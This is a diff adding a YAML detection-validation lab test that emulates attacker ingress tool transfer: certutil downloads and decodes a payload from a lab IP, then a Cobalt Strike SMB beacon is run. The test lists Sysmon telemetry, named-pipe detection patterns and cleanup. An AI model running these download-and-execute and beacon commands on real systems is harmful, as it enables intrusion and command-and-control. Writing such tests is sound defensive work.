@@ -1,0 +1,31 @@
+id: ADLAB-014
+name: Certutil Download and Cobalt Strike Named Pipe
+technique: T1105
+secondary_techniques:
+  - T1071.001
+tactic: command-and-control
+tool: certutil.exe / Cobalt Strike SMB beacon
+objective: Download a lab payload with certutil and create a Cobalt Strike SMB beacon using the default named pipes, then confirm the ingress-tool-transfer and named-pipe detections.
+destructive: false
+commands:
+  - runner: powershell
+    command: certutil.exe -urlcache -split -f http://10.10.10.50/adlab-payload.exe C:\Users\Public\adlab-payload.exe
+  - runner: powershell
+    command: certutil.exe -decode C:\Users\Public\adlab-payload.b64 C:\Users\Public\adlab-payload.exe
+  - runner: powershell
+    command: .\artifact.exe   # SMB beacon artifact; observe \msagent_* and \postex_* pipes on the target
+expected_telemetry:
+  - source: Sysmon
+    event_id: 1
+    notes: certutil.exe command line containing -urlcache or -decode
+  - source: Sysmon
+    event_id: 17
+    notes: Pipe created with name containing msagent_, postex_, status_, or msse-
+detections:
+  - certutil_download_or_decode
+  - cobalt_strike_named_pipe
+cleanup:
+  - Stop the beacon session on the team server and delete C:\Users\Public\adlab-payload.exe
+references:
+  - https://attack.mitre.org/techniques/T1105/
+  - https://attack.mitre.org/techniques/T1071/001/
